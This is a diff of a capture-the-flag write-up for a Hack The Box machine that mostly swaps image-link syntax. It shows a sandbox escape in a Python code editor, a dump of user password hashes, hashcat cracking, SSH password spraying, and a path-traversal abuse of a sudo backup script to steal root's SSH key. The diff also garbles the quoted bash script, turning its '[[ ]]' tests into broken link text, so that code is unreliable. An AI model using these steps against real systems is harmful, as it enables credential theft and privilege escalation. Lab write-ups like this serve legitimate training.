@@ -33,7 +33,7 @@ PORT     STATE SERVICE REASON         VERSION
 Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
 ```
 
-# Port 5000: Python Code Editor
+## Port 5000: Python Code Editor
 
 Port 5000 is serving a Python Code Editor web app.  
 
@@ -96,7 +96,7 @@ Using the `dir()` function, I iteratively examined the available properties and 
 _python "print(dir(db.session))"
 ```
 
-![[code - Enumerating session properties and methods.png]]
+![code - Enumerating session properties and methods](img/code%20-%20Enumerating%20session%20properties%20and%20methods.png)
 
 By testing different payload and consulting the [Session.query()](https://docs.sqlalchemy.org/en/20/orm/session_api.html#sqlalchemy.orm.Session.query) documentation, I was able to produce a list of User objects.   Examining a User object with the `dir()` function shows that there are `username` and `password` properties available.  I was then able to craft a payload that would dump this information for cracking
 
@@ -104,7 +104,7 @@ By testing different payload and consulting the [Session.query()](https://docs.s
 $ _python "print(db.session.query(User).all())"
 ```
 
-![[code - Enumerating users from database.png]]
+![code - Enumerating users from database](img/code%20-%20Enumerating%20users%20from%20database.png)
 
 By isolating the first result, I can use the `dir()` again to enumerate available properties.
 
@@ -112,7 +112,7 @@ By isolating the first result, I can use the `dir()` again to enumerate availabl
 _python "print(dir(db.session.query(User).all()[0]))"
 ```
 
-![[code - Enumerating User object properties.png]]
+![code - Enumerating User object properties](img/code%20-%20Enumerating%20User%20object%20properties.png)
 
 I used a simple for-loop to dump hashes from the database.
 
@@ -121,7 +121,7 @@ _python "for user in db.session.query(User).all():
     print(f\"{user.username}:{user.password}\")"
 ```
 
-![[code - Dumping user hashes.png]]
+![code - Dumping user hashes](img/code%20-%20Dumping%20user%20hashes.png)
 
 Both hashes crack with Hashcat and rockyou.txt.
 
@@ -129,7 +129,7 @@ Both hashes crack with Hashcat and rockyou.txt.
 hashcat -m 0 --user hashes /usr/share/wordlists/rockyou.txt
 ```
 
-![[code - Cracking user hashes.png]]
+![code - Cracking user hashes](img/code%20-%20Cracking%20user%20hashes.png)
 
 Testing these passwords against SSH shows that `martin` can log in to the box.
 
@@ -141,33 +141,33 @@ nxc ssh 10.129.231.240 \
 	--continue-on-success
 ```
 
-![[code - martin has SSH access.png]]
+![code - martin has SSH access](img/code%20-%20martin%20has%20SSH%20access.png)
 
-![[code - SSH access as martin.png]]
+![code - SSH access as martin](img/code%20-%20SSH%20access%20as%20martin.png)
 
 The user flag is not found in this user's home directory.
 
-![[code - No user flag in martin home dir.png]]
+![code - No user flag in martin home dir](img/code%20-%20No%20user%20flag%20in%20martin%20home%20dir.png)
 
 # Privesc: Path traversal in backup script
 
 Checking what `martin` can run as root, we see that he can run a script located at `/usr/bin/backy.sh`.  This script is globally readable.
 
-![[github/writing/HTB/img/code - commands martin can run as root.png]]
+![code - commands martin can run as root](img/code%20-%20commands%20martin%20can%20run%20as%20root.png)
 
-![[code - script is globally readable.png]]
+![code - script is globally readable](img/code%20-%20script%20is%20globally%20readable.png)
 
 ```bash
 #!/bin/bash
 
-if [[ $# -ne 1 ]]; then
+if [](%20$#%20-ne%201%20); then
     /usr/bin/echo "Usage: $0 <task.json>"
     exit 1
 fi
 
 json_file="$1"
 
-if [[ ! -f "$json_file" ]]; then
+if [ ! -f "$json_file" ](%20!%20-f%20"$json_file"%20); then
     /usr/bin/echo "Error: File '$json_file' not found."
     exit 1
 fi
@@ -183,7 +183,7 @@ directories_to_archive=$(/usr/bin/echo "$updated_json" | /usr/bin/jq -r '.direct
 is_allowed_path() {
     local path="$1"
     for allowed_path in "${allowed_paths[@]}"; do
-        if [[ "$path" == $allowed_path* ]]; then
+        if [ "$path" == $allowed_path* ](%20"$path"%20==%20$allowed_path*%20); then
             return 0
         fi
     done
@@ -204,7 +204,7 @@ This script is a wrapper for [vdbsh/backy](https://github.com/vdbsh/backy), whic
 
 We can see from the usage instructions that the script (and `backy`) accept a JSON file containing configuration information.  There is a sample in `/home/martin/backups/task.json`.
 
-![[github/writing/HTB/img/code - original tasks file.png]]
+![code - original tasks file](img/code%20-%20original%20tasks%20file.png)
 
 I copied this file to `/dev/shm/task.json` and was able to back up the `/root` directory.
 
@@ -219,7 +219,7 @@ I copied this file to `/dev/shm/task.json` and was able to back up the `/root` d
 }
 ```
 
-![[code - Malicious task.png]]
+![code - Malicious task](img/code%20-%20Malicious%20task.png)
 
 
 With the malicious configuration saved to `/dev/shm/task.json`, I ran the script with elevated privileges.  This successfully made a globally readable root-owned backup of `/root`, which includes the root flag as well as the private SSH key for the root user.
@@ -228,7 +228,7 @@ With the malicious configuration saved to `/dev/shm/task.json`, I ran the script
 sudo /usr/bin/backy.sh ./task.json
 ```
 
-![[code - Abusing backy to back up root dir.png]]
+![code - Abusing backy to back up root dir](img/code%20-%20Abusing%20backy%20to%20back%20up%20root%20dir.png)
 
 I extracted the private key and logged in as root to gain the root flag.
 
@@ -239,22 +239,22 @@ chmod 600 id_rsa
 ssh -i ./id_rsa root@localhost id
 ```
 
-![[code - Command execution as root.png]]
+![code - Command execution as root](img/code%20-%20Command%20execution%20as%20root.png)
 
 ```bash
 ssh -i ./id_rsa root@localhost
 ```
 
-![[code - Successful authentication as root.png]]
+![code - Successful authentication as root](img/code%20-%20Successful%20authentication%20as%20root.png)
 
-![[code - root flag.png]]
+![code - root flag](img/code%20-%20root%20flag.png)
 
 # User flag
 
 As root, we can retrieve the user flag from `/home/app-production/user.txt`.
 
 
-![[github/writing/HTB/img/code - User flag.png]]
+![code - User flag](img/code%20-%20User%20flag.png)
 
 
 # Post root: Wait a minute...
@@ -292,8 +292,8 @@ So let's try to do it the "intended" way from a location like `/home/martin`.  T
 }
 ```
 
-![[code - Path traversal payload.png]]
+![code - Path traversal payload](img/code%20-%20Path%20traversal%20payload.png)
 
-![[code - Abusing path traversal vulnerability.png]]
+![code - Abusing path traversal vulnerability](img/code%20-%20Abusing%20path%20traversal%20vulnerability.png)
 
 
